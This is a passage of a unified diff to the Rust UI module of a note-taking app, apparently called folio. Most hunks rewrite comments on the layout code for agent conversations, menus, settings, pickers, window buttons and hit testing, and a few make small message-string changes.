             let at = place_in(&buffer, "> ".len() + talk.caret());
             let (x, y) = match (at, talk.input.is_empty()) {
                 (Some(at), false) => at,
@@ -4816,8 +4721,7 @@ impl Ui {
         self.agent_text.push((buffer, placed(below, whole)));
         below -= inner;
 
-        // Above that, when it asks leave for something: what for, and the
-        // answers there are, each of which can be clicked.
+        // Above the input, show a permission request with clickable answers.
         if let Some(asking) = &talk.asking {
             let mut lines = Vec::new();
             let question = format!("{}?", asking.title);
@@ -4841,7 +4745,7 @@ impl Ui {
                 h: tall + inner,
                 color: self.theme.panel,
             });
-            // Each answer is on a row of its own, under the question.
+            // Each answer has its own row below the question.
             let rows: Vec<(usize, f32, f32)> = buffer
                 .layout_runs()
                 .map(|run| (run.line_i, run.line_top, run.line_height))
@@ -4874,8 +4778,8 @@ impl Ui {
             below = y - inner;
         }
 
-        // Between: what was said and done, the latest at the bottom. Laid
-        // out when it changes, not for every frame.
+        // Between them, the conversation shows latest at the bottom, laid out
+        // only when it changes.
         let made = self.renderer.generation();
         let key = (
             talk.version,
@@ -4884,9 +4788,8 @@ impl Ui {
             made,
         );
         if !(self.agent_said.as_ref()).is_some_and(|said| said.key == key) {
-            // (Another conversation than the one laid out last is shown
-            // from its end, not from as far back as that one was scrolled.
-            // Each counts up from a number of its own, far from any other.)
+            // Show a different conversation from its end: each conversation
+            // counts versions from a distinct high base.
             let another = |said: &Said| said.key.0 >> 32 != key.0 >> 32;
             if self.agent_said.as_ref().is_some_and(another) {
                 self.agent_scroll = 0.0;
@@ -4909,7 +4812,7 @@ impl Ui {
             return;
         };
         let room = (below - above).max(line_px);
-        // Scrolled back by no more than there is to scroll back through.
+        // Clamp the scroll offset to the conversation height.
         self.agent_scroll = (self.agent_scroll)
             .clamp(0.0, (said.tall - room).max(0.0))
             .round();
@@ -4920,8 +4823,8 @@ impl Ui {
         .round();
         let clip = [left + border, above, left + width, below];
         said.placed = placed(y, clip);
-        // Math, where it has been typeset: on a line of its own, in the
-        // middle of it; within a line, where room was left for it.
+        // Place typeset math: centred on its own line, or in its room within a
+        // line.
         for (line, room, picture) in &said.pictures {
             let (wide, tall) = (picture.width as f32, picture.height as f32);
             let mut runs = said.buffer.layout_runs().filter(|run| run.line_i == *line);
@@ -4954,7 +4857,7 @@ impl Ui {
                 });
             }
         }
-        // Behind code, a panel of its own; and a rule where one is drawn.
+        // Draw a panel behind code and a rule where the text has one.
         let (code, rule) = (self.theme.panel, self.theme.panel_border);
         for run in said.buffer.layout_runs() {
             let (from, to) = (y + run.line_top, y + run.line_top + run.line_height);
@@ -4983,8 +4886,8 @@ impl Ui {
         }
     }
 
-    /// The picture of a piece of math in what an agent said, at the size of
-    /// the panel's text, once it has been made. Agents write math as LaTeX.
+    /// Returns the picture of a math piece in agent text, at the panel text
+    /// size, once it exists. Agents write math as LaTeX.
     fn said_picture(&self, typeset: &Typeset) -> Option<Arc<Picture>> {
         let (source, display) = match typeset {
             Typeset::Math(source) => (source, false),
@@ -5004,11 +4907,9 @@ impl Ui {
         }
     }
 
-    /// The lines of a conversation, ready to lay out, each with what is
-    /// drawn behind it, and the pictures in it. What the agent said is
-    /// Markdown, and is shown as Markdown is in a note: headings, emphasis,
-    /// lists, quotations, tables in columns, math typeset, code in its
-    /// colours. What was said to it, and what it thought, are as written.
+    /// Returns the conversation lines for layout, with the mark behind each and
+    /// the pictures. Agent text renders as Markdown, and the rest shows as
+    /// written.
     #[allow(clippy::type_complexity)]
     fn said_lines(
         &self,
@@ -5057,8 +4958,8 @@ impl Ui {
                         .split('\n')
                         .map(|line| line.trim_end_matches('\r'))
                         .collect();
-                    // A piece of math takes as many characters as its
-                    // picture is wide, once there is one.
+                    // A math piece takes as many characters as its picture
+                    // width needs.
                     let room = |typeset: &Typeset| {
                         let picture = self.said_picture(typeset)?;
                         Some((picture.width as f32 / cell).ceil().max(1.0) as usize)
@@ -5069,15 +4970,15 @@ impl Ui {
                         lines: 0..source.len(),
                         block: Block::default(),
                         rendered: true,
-                        // (Nobody is editing it: nothing is shown as written.)
+                        // No line is under edit, so none shows as written.
                         editing: (usize::MAX, usize::MAX),
                         cursor: (usize::MAX, 0),
                         pictures: &room,
                         columns: None,
                     });
                     for shown in rendered.lines {
-                        // The lines that open and close a block of code
-                        // are its edges, not something to read.
+                        // Fence lines of a code block are only edges, not text
+                        // to read.
                         let fence = shown.kind == LineKind::Fence;
                         let mark = match shown.kind {
                             LineKind::Fence | LineKind::Code => Mark::Code,
@@ -5089,9 +4990,8 @@ impl Ui {
                             true => attrs.clone().weight(Weight::BOLD),
                             false => attrs.clone(),
                         };
-                        // Room for what is typeset: a line to itself as
-                        // tall as its picture, a line with math in it tall
-                        // enough for the math, a line folded away none.
+                        // Picture lines are as tall as the picture, math lines
+                        // as tall as the math, collapsed lines take no room.
                         let drawn = |embed: &markdown::Embed| {
                             let picture = self.said_picture(&embed.piece)?;
                             Some((embed.shown.clone(), picture))
@@ -5185,24 +5085,23 @@ impl Ui {
         (lines, marks, pictures)
     }
 
-    /// The Space menu: a strip above the status line listing each quick
-    /// action beside the key that runs it. Each can be clicked too.
+    /// Lays out the Space menu: a strip above the status line with each action
+    /// and its key. Each entry is also clickable.
     fn layout_menu(&mut self, fonts: &mut FontSystem, menu: &Menu, pad: f32, status_height: f32) {
         let font_px = self.small_px();
         let row = (self.small_line_px() + 4.0 * self.scale).round();
         let inner = (14.0 * self.scale).round();
-        // As wide as the longest of what is listed, within reason.
+        // Column width follows the longest entry, from 30 to 60 characters.
         let longest = menu.entries.iter().map(|entry| entry.label.chars().count());
-        // (A picture is two characters wide, and has a space after it.)
+        // An icon is two characters wide and has a space after it.
         let lead = if icon_font().is_some() { 11 } else { 8 };
         let across = (longest.max().unwrap_or(0) + lead).clamp(30, 60) as f32;
         let column_width = across * ADVANCE_EM * font_px;
         let columns = (((self.width - 2.0 * inner) / column_width).floor() as usize).clamp(1, 4);
         let rows = menu.entries.len().div_ceil(columns);
         let head = usize::from(!menu.title.is_empty());
-        // In a window too short for that many rows there are more columns,
-        // each of them narrower: everything on the menu is on it, and none
-        // of it above the top of the window.
+        // A short window gets more, narrower columns, so all entries fit below
+        // the window top.
         let room = self.height - status_height - self.tab_bar_height - 2.0 * inner;
         let most = ((room / row).floor() as usize).saturating_sub(head).max(1);
         let (columns, column_width) = match rows > most {
@@ -5268,8 +5167,7 @@ impl Ui {
             let mut lines = Vec::with_capacity(rows);
             for (at, (index, entry)) in entries.enumerate() {
                 let picture = iconed(entry.icon);
-                // What switches something has a mark for its picture while
-                // that thing is on, and nothing while it is off.
+                // A toggle entry shows a check mark as its icon while it is on.
                 let mark = |on: bool| if on { '\u{2713}' } else { ' ' };
                 let lead = match (picture.is_empty(), entry.on) {
                     (true, None) => format!("{:<5}", entry.key),
@@ -5325,9 +5223,8 @@ impl Ui {
         }
     }
 
-    /// The window's own buttons, at the right-hand end of the bar across
-    /// its top: put it away, make it as large as the screen (or as it was),
-    /// close it. The rest of the bar is what the window is moved by.
+    /// Lays out the window buttons at the right end of the title bar: minimize,
+    /// maximize or restore, and close. The rest of the bar moves the window.
     fn layout_frame(&mut self) {
         self.window_targets.clear();
         self.title_bar = None;
@@ -5379,18 +5276,19 @@ impl Ui {
             });
             self.window_targets.push((rect, Target::Window(button)));
         }
-        // (Glyphs of colours and sizes no longer shown are let go.)
+        // Clear the glyph cache when it exceeds 24 entries, to release unused
+        // colours and sizes.
         if self.frame_glyphs.len() > 24 {
             self.frame_glyphs.clear();
         }
     }
 
-    /// How wide each of the window's own buttons is.
+    /// Returns the width of each window button.
     fn frame_button_px(&self) -> f32 {
         (46.0 * self.scale).round()
     }
 
-    /// A line of text of the page of settings, put where it goes.
+    /// Lays out one text line of the settings page at its position.
     #[allow(clippy::too_many_arguments)]
     fn page_text(
         &mut self,
@@ -5421,10 +5319,8 @@ impl Ui {
         self.overlay_text.push((buffer, Placed { x, y, clip }));
     }
 
-    /// The settings, as a list over the note: a line to type in, which
-    /// narrows them down, and under it sections of rows, each with what it
-    /// is called on the left and what changes it on the right. The row that
-    /// is chosen says what it does.
+    /// Lays out the settings over the note: a filter line and sections of rows
+    /// with name and control. The selected row also shows its description.
     fn layout_settings(
         &mut self,
         fonts: &mut FontSystem,
@@ -5441,7 +5337,7 @@ impl Ui {
         let border = scale.round().max(1.0);
         let metrics = Metrics::new(font_px, line);
 
-        // Where everything goes down the list, from its top.
+        // Compute the position of each header and row down from the list top.
         let mut down = 0.0;
         let mut heads = Vec::with_capacity(page.sections.len());
         let mut rows = Vec::with_capacity(page.len());
@@ -5455,10 +5351,8 @@ impl Ui {
         }
         let tall = down.max(row);
 
-        // As much of it as fits down the window is shown at once, in the
-        // box that lists and questions have. (How tall the box's own rows
-        // are, and where what is in it starts, are the box's to say: they
-        // are worked out here the same way, to know how much will fit.)
+        // Show as many rows as fit in the list box, with box metrics computed
+        // as the box computes them.
         let box_row = (line + 6.0 * scale).round();
         let inner = (14.0 * scale).round();
         let top = (self.tab_bar_height + pad * 1.4).round();
@@ -5481,8 +5375,7 @@ impl Ui {
         let (left, right) = (frame.text_left, frame.left + frame.width - frame.inner);
         let clip = meet(frame.clip, area);
 
-        // Whose settings these are, at the end of the line that says what
-        // this is.
+        // Show the vault of these settings at the end of the title line.
         let vault = page.vault.clone();
         let wide = vault.chars().count() as f32 * cell;
         let spans = [(0..vault.len(), self.theme.dim)];
@@ -5511,7 +5404,7 @@ impl Ui {
         let origin = (area[1] - self.page_scroll).round();
 
         if page.is_empty() {
-            let text = "No matches".to_owned();
+            let text = "There are no matches".to_owned();
             let spans = [(0..text.len(), self.theme.dim)];
             let down = ((row - line) / 2.0).round();
             self.page_text(
@@ -5570,7 +5463,8 @@ impl Ui {
                     (right, y, row),
                     area,
                 );
-                // What it is called; and, for the one chosen, what it does.
+                // Show the setting name, and its description on the selected
+                // row.
                 let mut text = setting.name.to_owned();
                 let mut spans = vec![(0..text.len(), self.theme.text)];
                 if chosen && !setting.about.is_empty() {
@@ -5593,8 +5487,8 @@ impl Ui {
         }
     }
 
-    /// What a row of the settings is changed with, at the row's right-hand
-    /// end. Returns where it starts, across the window.
+    /// Lays out the control of a settings row at its right end. Returns the
+    /// left edge of the control.
     fn layout_control(
         &mut self,
         fonts: &mut FontSystem,
@@ -5611,7 +5505,7 @@ impl Ui {
         let text_y = y + ((row - line) / 2.0).round();
         let inset = (4.0 * scale).round();
         let round = (5.0 * scale).round();
-        // A stretch of text with something to press under it.
+        // `part` draws a span of text with an optional clickable background.
         let part = |ui: &mut Ui,
                     fonts: &mut FontSystem,
                     text: String,
@@ -5635,7 +5529,7 @@ impl Ui {
                     .push((place, Target::SettingPart(index, target)));
             }
         };
-        // Whether the pointer is on a stretch that starts at `x`.
+        // `hot` is true if the pointer is on a span that starts at `x`.
         let hot = |ui: &Ui, x: f32, chars: usize| {
             ui.pointed(&meet([x, y, x + chars as f32 * cell, y + row], region))
         };
@@ -5662,8 +5556,8 @@ impl Ui {
                         knob / 2.0,
                     ),
                 ];
-                // (Cut by the edge of the list, it is not drawn: a part of
-                // a round thing is not round.)
+                // Skip a clipped piece, because part of a round shape is not
+                // round.
                 for (rect, color, radius) in pieces {
                     if meet(rect, region) == rect {
                         round_quad(
@@ -5686,7 +5580,8 @@ impl Ui {
                 options,
                 chosen: on,
             } => {
-                // All of them on one field, the one that is chosen marked.
+                // All options share one field, and the selected option is
+                // marked.
                 let chars: usize = options
                     .iter()
                     .map(|option| option.chars().count() + 2)
@@ -5741,8 +5636,8 @@ impl Ui {
                 x
             }
             Control::Go(now) => {
-                // The end of it, if it is long: that is the part that tells
-                // one place from another.
+                // Truncate a long value at its start, because the end tells
+                // places apart.
                 let most = 36;
                 let count = now.chars().count();
                 let shown: String = match count > most {
@@ -5777,9 +5672,9 @@ impl Ui {
         (cells.floor() as usize).saturating_sub(3)
     }
 
-    /// The frame shared by pickers and input boxes: a bordered box near the
-    /// top with a title and a line being typed. Returns where the box is and
-    /// where content below the typed line starts.
+    /// Lays out the shared frame of pickers and input boxes: a bordered box
+    /// with a title and an input line. Returns the box position and the start
+    /// of the content below the input line.
     fn layout_box(
         &mut self,
         fonts: &mut FontSystem,
@@ -5864,7 +5759,7 @@ impl Ui {
                 metrics,
             };
         };
-        // The line being typed, on a darker field, with a caret.
+        // Draw the input line on a darker field, with a caret.
         let query_top = top + inner + row;
         round_quad(
             &mut self.overlay_quads,
@@ -5890,13 +5785,14 @@ impl Ui {
             vec![styled_line(line, &attrs, &spans)],
         );
         let typed_width = query.layout_runs().next().map_or(0.0, |run| run.line_w);
-        // Where the cursor is: after what is typed, until it is moved back.
+        // The caret is after the typed text unless the cursor moves back.
         let lead = "> ".len();
         let before = match cursor >= typed.len() {
             true => typed_width,
             false => span_extent(&query, 0..lead + cursor).map_or(0.0, |(x, w)| x + w),
         };
-        // Scroll the input horizontally while keeping context before the caret.
+        // Scroll the input horizontally, with some context kept before the
+        // caret.
         let caret = ADVANCE_EM * font_px;
         let room = clip[2] - text_left;
         let to_end = (typed_width + caret - room).max(0.0);
@@ -5938,24 +5834,21 @@ impl Ui {
         }
     }
 
-    /// A picker: a line to type in and the matches under it. A row can be
-    /// clicked to choose it; the row that is selected (the one the pointer
-    /// is on, if it is on one) shows what else can be done with it.
+    /// Lays out a picker: an input line and the matches below it. A click
+    /// selects a row, and the selected row shows its action buttons.
     fn layout_picker(&mut self, fonts: &mut FontSystem, picker: &Picker, pad: f32) {
-        // (A question has answers to choose from: nothing is typed to find
-        // one.)
+        // A confirmation has answers to choose, with no input line.
         let asked = picker.kind == PickerKind::Confirm;
-        // How many things it is a list of: not counting the ways to make
-        // another, or to go somewhere else.
+        // The title count excludes the entries that create an item or go
+        // elsewhere.
         let title = match picker.count() {
             Some(count) if count > 0 => format!("{}  ({count})", picker.heading()),
             _ => picker.heading(),
         };
         let hint = picker.hint();
         let extra = if hint.is_empty() { 0.0 } else { 1.2 };
-        // As many rows as fit down the window, and no more than a list
-        // shows at once. (How tall the box's rows are, and where its rows
-        // start, are the box's to say: worked out here the same way.)
+        // Use as many rows as fit, up to `Picker::MAX_VISIBLE_ROWS`, with box
+        // metrics computed as the box computes them.
         let box_row = (self.small_line_px() + 6.0 * self.scale).round();
         let inner = (14.0 * self.scale).round();
         let head = if asked { 1.0 } else { 2.0 };
@@ -5970,9 +5863,7 @@ impl Ui {
         let cell = ADVANCE_EM * self.small_px();
         let across = ((frame.clip[2] - frame.text_left) / cell).floor().max(4.0) as usize;
 
-        // The matches, moved just far enough for the selected one to be in
-        // view: the list stays where it is while the selection moves about
-        // within what is shown, as it does under the pointer.
+        // Scroll the matches only enough to keep the selection in view.
         let first = folio_app::first_visible_row(
             self.list_first,
             picker.selected,
@@ -5992,7 +5883,7 @@ impl Ui {
                 Some(false) => "  ",
                 None => "",
             };
-            // (A row that is marked on or off has its mark for a picture.)
+            // A row with a check state uses its mark as the icon.
             let picture = match item.checked {
                 Some(_) => String::new(),
                 None => iconed(item.icon()),
@@ -6030,8 +5921,7 @@ impl Ui {
                 (label.clone(), self.theme.text),
                 (label.end..text.len(), self.theme.dim),
             ];
-            // Emphasise the characters that matched what was typed. (Those
-            // of them that are still there, in a name that was cut.)
+            // Emphasise the matched characters that remain in a truncated name.
             let shown = named.chars().count() - usize::from(named != item.label);
             let matched = item.matched.iter().filter(|&&matched| matched < shown);
             spans.extend(matched.map(|&matched| {
@@ -6075,8 +5965,7 @@ impl Ui {
             }
             self.overlay_targets.push((rect, Target::Row(at)));
 
-            // What else can be done with the selected row, as buttons at
-            // its right-hand end.
+            // Show the actions of the selected row as buttons at its right end.
             if at == picker.selected {
                 let mut right = rect[2] - frame.inner * 0.5;
                 for (index, button) in item.buttons.iter().enumerate().rev() {
@@ -6170,7 +6059,7 @@ impl Ui {
         }
     }
 
-    /// A single line to type into, such as a quick capture.
+    /// Lays out a single-line input box, such as quick capture.
     fn layout_input(&mut self, fonts: &mut FontSystem, input: &InputBox, pad: f32) {
         let typed = Some((input.text.as_str(), input.caret()));
         let hint = input.hint().to_owned();
@@ -6200,11 +6089,11 @@ impl Ui {
         ));
     }
 
-    /// The frame laid out by the last call to [`Ui::layout`].
+    /// Returns the frame from the last call to [`Ui::layout`].
     pub fn scene(&self) -> Scene<'_> {
         let small_left = self.status_left_x;
         let foot = self.body_top + self.body_height;
-        // Each pane's text, in its own stretch of the window.
+        // The text of each pane is clipped to its own area.
         let text_of = |pane: &'_ Pane| -> (f32, [f32; 4]) {
             let top = (self.body_top - pane.lift).round();
             (top, [pane.left, self.tab_bar_height, pane.right, foot])
@@ -6286,9 +6175,8 @@ impl Ui {
                 color: self.theme.text,
             });
         }
-        // Line numbers go where the text is now, which the side panel and
-        // the width of the window move: and nowhere, while something else
-        // has all of the note's room.
+        // Place line numbers at the current text position, and hide them while
+        // another item covers the note area.
         for pane in [Some(&self.pane), self.other.as_ref()]
             .into_iter()
             .flatten()
@@ -6359,8 +6247,8 @@ impl Ui {
                     images: &self.overlay_images,
                     texts: placed(&self.overlay_text),
                 },
-                // (What is being composed is over everything: it is where
-                // the typing is, whatever that is in.)
+                // Composition text is the top layer, because it is at the input
+                // position in any item.
                 Layer {
                     quads: &self.ime_quads,
                     rounds: &[],
@@ -6371,29 +6259,28 @@ impl Ui {
         }
     }
 
-    /// What is under a point in the window, if anything that can be clicked.
+    /// Returns the click target under a window point, if any.
     pub fn hit(&self, x: f32, y: f32, rope: &Rope) -> Option<Target> {
         let within = |rect: &Rect| x >= rect[0] && x < rect[2] && y >= rect[1] && y < rect[3];
         let topmost = |targets: &[(Rect, Target)]| {
             let found = targets.iter().rev().find(|(rect, _)| within(rect));
             found.map(|(_, target)| target.clone())
         };
-        // The window's own buttons are over everything.
+        // Window buttons are above everything.
         if let Some(target) = topmost(&self.window_targets) {
             return Some(target);
         }
-        // The bar across the top, where the window draws it, is what the
-        // window is moved by, wherever nothing else is on it.
+        // The title bar moves the window wherever nothing else is on it.
         let on_bar = self.title_bar.is_some_and(|bar| within(&bar));
         let bar = on_bar.then_some(Target::Window(Frame::Drag));
-        // A menu or list that is up is over everything else.
+        // An open menu or list is above everything else.
         if let Some(frame) = &self.overlay_frame {
             let over = topmost(&self.overlay_targets).or(within(frame).then_some(Target::Inside));
             if over.is_some() {
                 return over;
             }
-            // And has every click while it is up; the page of settings
-            // leaves what is around it to be clicked.
+            // A modal overlay receives all clicks, but the settings page leaves
+            // the area around it clickable.
             if self.overlay_modal {
                 return bar;
             }
@@ -6407,15 +6294,14 @@ impl Ui {
         if x < self.side_width {
             return None;
         }
-        // A page of a Typst note's preview is clicked to go to where what
-        // is on it there was written.
+        // A click on a Typst preview page goes to its source position.
         if let Some(place) = self.page_at(x, y) {
             return Some(place);
         }
         if y < self.body_top || y > self.body_top + self.body_height || self.over_preview(x) {
             return None;
         }
-        // Re-run hit testing after focus changes.
+        // Run the hit test again after the focus change.
         if self.over_other(x) {
             return Some(Target::OtherPane);
         }
@@ -6443,7 +6329,7 @@ impl Ui {
         {
             return Some(Target::Checkbox(start));
         }
-        // From the character shown there, back to the one in the source.
+        // Convert the display column to the source column.
         let display_column = shown
             .text
             .char_indices()
@@ -6454,9 +6340,8 @@ impl Ui {
         ))
     }
 
-    /// The place in the note's text nearest a point in the window, for a
-    /// selection being dragged: a point outside the text counts as on its
-    /// nearest edge.
+    /// Returns the text position nearest a window point, for a drag selection.
+    /// A point outside the text counts as on its nearest edge.
     pub fn hit_text(&self, x: f32, y: f32, rope: &Rope) -> Option<usize> {
         let left = self.pane.body_left;
         let x = between(x, left, left + self.pane.text_width);
@@ -6485,38 +6370,36 @@ impl Ui {
                     .min(end),
             );
         }
-        // Below the last line: the end of what is shown.
+        // Below the last line, return the end of the last shown line.
         let last = self.line_row(self.pane.lines.len().checked_sub(1)?)?;
         let last = self.line_of(last)?.min(rope.len_lines() - 1);
         Some(line_end(rope, last))
     }
 
-    /// Scroll by so many lines of text, as the wheel does, taking the
-    /// cursor along if it would leave the screen. Where the view glides it
-    /// gets there over the frames that follow; otherwise it is there now.
+    /// Scrolls by `delta` lines, as the wheel does, and moves the cursor if it
+    /// leaves the screen. A smooth view reaches the position over the next
+    /// frames, otherwise at once.
     #[cfg(test)]
     fn scroll_lines(&mut self, fonts: &mut FontSystem, view: &mut View<'_>, delta: isize) {
         self.scroll_by(fonts, view, delta as f32);
     }
 
-    /// Scroll by so many lines of text, or any part of one (which is what a
-    /// touchpad asks for), taking the cursor along if it would leave the
-    /// screen. Where the view glides it gets there over the frames that
-    /// follow; otherwise it is there now.
+    /// Scrolls by `lines` lines of text, fractions included, and moves the
+    /// cursor to keep it on screen. With smooth scroll, the view reaches the
+    /// target over the next frames.
     pub fn scroll_by(&mut self, fonts: &mut FontSystem, view: &mut View<'_>, lines: f32) {
         self.wheel_turned(fonts, view, lines, true);
     }
 
-    /// Whether a point across the window is over the pane that has not got
-    /// the keys, where there are two panes.
+    /// Returns true if `x` is over the pane without focus, in a two-pane
+    /// layout.
     pub fn over_other(&self, x: f32) -> bool {
         let over = |pane: &Pane| x >= pane.left && x < pane.right;
         self.other.as_ref().is_some_and(over)
     }
 
-    /// Scroll the pane that has not got the keys, as [`Ui::scroll_by`]
-    /// scrolls the one that has: the wheel moves the pane it is over, and
-    /// the keys stay where they are.
+    /// Scrolls the pane without focus, as [`Ui::scroll_by`] scrolls the focused
+    /// pane. The focus does not move.
     pub fn scroll_other(&mut self, fonts: &mut FontSystem, view: &mut View<'_>, lines: f32) {
         self.wheel_turned(fonts, view, lines, false);
     }
@@ -6539,7 +6422,8 @@ impl Ui {
         };
         pane.wheel += lines * line_px;
         if glides {
-            // Not so far ahead that it goes on long after the wheel stops.
+            // Clamp the pending distance so the glide ends soon after the wheel
+            // stops.
             let most = 3.0 * tall.max(line_px);
             pane.wheel = pane.wheel.clamp(-most, most);
             self.gliding = true;
@@ -6549,8 +6433,7 @@ impl Ui {
     }
 }
 
-/// A note as a pane is to show it: what the workspace says of the note,
-/// and of the pane.
+/// The workspace state of a note and of the pane that shows it.
 #[derive(Clone, Copy)]
 struct Showing<'a> {
     path: &'a str,
@@ -6558,52 +6441,49 @@ struct Showing<'a> {
     others: &'a [(usize, usize)],
     problems: &'a [Problem],
     outputs: (&'a [Output], u64),
-    /// Whether this is the pane that has the keys.
+    /// True if the pane has the keyboard focus.
     keys: bool,
-    /// For a pane that has not: the line and column at which text is being
-    /// typed into its note, from the pane that has.
+    /// Line and column of text input in the note, from the focused pane, for a
+    /// pane without focus.
     typing: Option<(usize, usize)>,
-    /// Which pane it is: the left one or the only one, or the right one.
+    /// Pane position: the left or only pane, or the right pane.
     side: usize,
 }
 
-/// What every pane of a frame is laid out with.
+/// Layout values shared by every pane of a frame.
 #[derive(Clone, Copy)]
 struct Shared<'a> {
     rendered: bool,
     smooth: bool,
     spelling: Option<&'a Speller>,
     completion: Option<&'a Completion>,
-    /// Whether a menu or a list is up over the note.
+    /// True if a menu or a list is open over the note.
     covered: bool,
-    /// Whether the keys are somewhere other than the note: with an agent,
-    /// or in the terminal.
+    /// True if the keyboard focus is in an agent or in the terminal, not in the
+    /// note.
     elsewhere: bool,
-    /// How long it has been since the last frame.
+    /// Time since the last frame, in seconds.
     moment: f32,
-    /// How much of the foot of the window is not the note's: the status
-    /// line, and the terminal's pane where there is one.
+    /// Height at the bottom of the window outside the note: the status line and
+    /// any terminal pane.
     below: f32,
 }
 
-/// What the note's text is laid out from, besides the text itself: handed
-/// about by what moves the view.
+/// Inputs to the layout of the note text, other than the text itself.
 #[derive(Clone, Copy)]
 struct Shown<'a> {
-    /// How many lines of text fit down the window.
+    /// Number of text lines that fit in the window height.
     rows: usize,
     path: &'a str,
     rendered: bool,
     outputs: (&'a [Output], u64),
 }
 
-/// How long the view takes to cover most of the way to where it is going,
-/// in seconds.
+/// Time for the view to cover most of the distance to its target, in seconds.
 const GLIDE: f32 = 0.055;
 
-/// How far to go in this frame towards somewhere `left` pixels off: a part
-/// of what is left that grows with how long the frame took, in whole pixels
-/// so that text stays sharp, and never less than one, so that it arrives.
+/// Returns the step of this frame toward a target `left` pixels away, in whole
+/// pixels and at least one pixel.
 fn ease(left: f32, moment: f32) -> f32 {
     let step = (left * (1.0 - (-moment / GLIDE).exp())).round();
     match step.abs() < 1.0 {
@@ -6612,19 +6492,18 @@ fn ease(left: f32, moment: f32) -> f32 {
     }
 }
 
-/// Like `clamp`, but gives `low` instead of panicking when `low > high`.
 fn between(place: f32, low: f32, high: f32) -> f32 {
     place.min(high).max(low)
 }
 
-/// Exclude the empty line after a trailing newline.
+/// Returns the line count, without the empty line after a final newline.
 fn written_lines(rope: &Rope) -> usize {
     let (lines, chars) = (rope.len_lines(), rope.len_chars());
     let ends_broken = chars > 0 && rope.char(chars - 1) == '\n';
     if ends_broken { lines - 1 } else { lines }
 }
 
-/// The row made under a piece being edited: nothing of the note's is on it.
+/// Returns the blank row under the piece that the user edits.
 fn room_line() -> markdown::Line {
     markdown::Line {
         text: " ".to_owned(),
@@ -6639,8 +6518,7 @@ fn room_line() -> markdown::Line {
     }
 }
 
-/// A line of what code printed, shown under the code without being a line
-/// of the note.
+/// Returns a row of code output, shown under the code and not part of the note.
 fn printed_line(text: String) -> markdown::Line {
     let style = markdown::Style {
         tone: Tone::Quote,
@@ -6663,7 +6541,7 @@ fn printed_line(text: String) -> markdown::Line {
     }
 }
 
-/// A row for a picture that code made, shown in the same way.
+/// Returns a row for a picture from code output, not part of the note.
 fn picture_line(piece: Typeset) -> markdown::Line {
     markdown::Line {
         kind: LineKind::Picture { collapsed: 0 },
@@ -6676,7 +6554,7 @@ fn picture_line(piece: Typeset) -> markdown::Line {
     }
 }
 
-/// Text that was laid out along with where it goes, ready to draw.
+/// Converts laid-out texts and their positions into text blocks to draw.
 fn placed_text(texts: &[(Buffer, Placed)], color: Rgba) -> Vec<TextBlock<'_>> {
     let mut blocks = Vec::with_capacity(texts.len());
     for (buffer, placed) in texts {
@@ -6691,7 +6569,7 @@ fn placed_text(texts: &[(Buffer, Placed)], color: Rgba) -> Vec<TextBlock<'_>> {
     blocks
 }
 
-/// Where a box overlay put itself, for what goes inside it.
+/// The position of a box overlay, for the content inside it.
 struct BoxFrame {
     left: f32,
     width: f32,
@@ -6708,8 +6586,7 @@ struct Caret {
     x: f32,
     top: f32,
     height: f32,
-    /// Where the baseline of the row's text is, down from the top of the
-    /// text.
+    /// Distance from the top of the text to the baseline of the row text.
     baseline: f32,
     /// Width of the character under the cursor, if there is one.
     glyph_width: Option<f32>,
@@ -6719,12 +6596,12 @@ fn to_color(c: Rgba) -> glyphon::Color {
     glyphon::Color::rgba(c.0, c.1, c.2, c.3)
 }
 
-/// What is said where a Typst package is waited for.
+/// Returns the message to show while a Typst package is fetched.
 fn fetching(package: &str) -> String {
-    format!("Fetching {package}\u{2026}")
+    format!("folio fetches {package}\u{2026}")
 }
 
-/// A line of a Typst note: shown as written, with headings picked out.
+/// Returns a line of a Typst note as written, with headings marked.
 fn typst_line(source: &str) -> markdown::Line {
     let level = source.chars().take_while(|&c| c == '=').count();
     let heading = (1..=6).contains(&level) && source[level..].starts_with(' ');
@@ -6753,8 +6630,8 @@ fn typst_line(source: &str) -> markdown::Line {
     }
 }
 
-/// One line of text with coloured stretches. Later spans paint over earlier
-/// ones.
+/// Returns one line of text with coloured spans. Later spans override earlier
+/// spans.
 fn styled_line(text: String, attrs: &Attrs, spans: &[(Range<usize>, Rgba)]) -> BufferLine {
     let mut styles = AttrsList::new(attrs);
     for (range, color) in spans {
@@ -6765,12 +6642,9 @@ fn styled_line(text: String, attrs: &Attrs, spans: &[(Range<usize>, Rgba)]) -> B
     BufferLine::new(text, LineEnding::Lf, styles, Shaping::Advanced)
 }
 
-/// Have the pictures in a line drawn as pictures. A picture is a character
-/// of the typeface of pictures, whatever the text round it is set in: left
-/// to itself it would be looked for in any typeface that has something at
-/// that place, and found wrong. And it is set half as large again as the
-/// text, which is two cells wide: one the size of a letter is hard to make
-/// out.
+/// Sets each icon in `line` in the icon typeface, two cells wide at 1.5 times
+/// the text size. Without this, fallback can pick a wrong glyph from another
+/// typeface.
 fn pictures_in(line: &mut BufferLine, family: &'static str, metrics: Metrics) {
     let places: Vec<(usize, usize)> = (line.text().char_indices())
         .filter(|(_, c)| is_icon(*c))
@@ -6792,15 +6666,9 @@ fn pictures_in(line: &mut BufferLine, family: &'static str, metrics: Metrics) {
     line.set_attrs_list(styles);
 }
 
-/// Replace a buffer's lines and lay them out.
-///
-/// Replacing the lines directly does not mark the buffer as needing layout,
-/// so any change of size or metrics is settled on an empty buffer first, and
-/// then each new line is laid out explicitly.
-///
-/// This is for the interface, which is set on a grid: every character a
-/// whole number of pixels wide, and one that comes from another typeface (a
-/// picture, a letter this one lacks) made to fit a cell or two.
+/// Replaces the lines of `buffer` and lays them out on the interface grid.
+/// Every character is a whole number of pixels wide, and a glyph from another
+/// typeface fills one or two cells.
 fn set_lines(
     buffer: &mut Buffer,
     fonts: &mut FontSystem,
@@ -6819,8 +6687,8 @@ fn set_lines(
     lay_lines(buffer, fonts, metrics, width, wrap, lines);
 }
 
-/// The same for a note's text, which is in whatever typeface was chosen
-/// for it, and in more than one size.
+/// Replaces the lines of `buffer` with note text and lays them out in the note
+/// typeface, in several sizes.
 fn set_body_lines(
     buffer: &mut Buffer,
     fonts: &mut FontSystem,
@@ -6841,7 +6709,7 @@ fn lay_lines(
     wrap: Wrap,
     lines: Vec<BufferLine>,
 ) {
-    // Letters start on whole pixels: between them they look soft.
+    // Hints put letters on whole pixels: between pixels, letters look soft.
     buffer.set_hinting(Hinting::Enabled);
     buffer.lines.clear();
     buffer.set_metrics(metrics);
@@ -6856,7 +6724,8 @@ fn lay_lines(
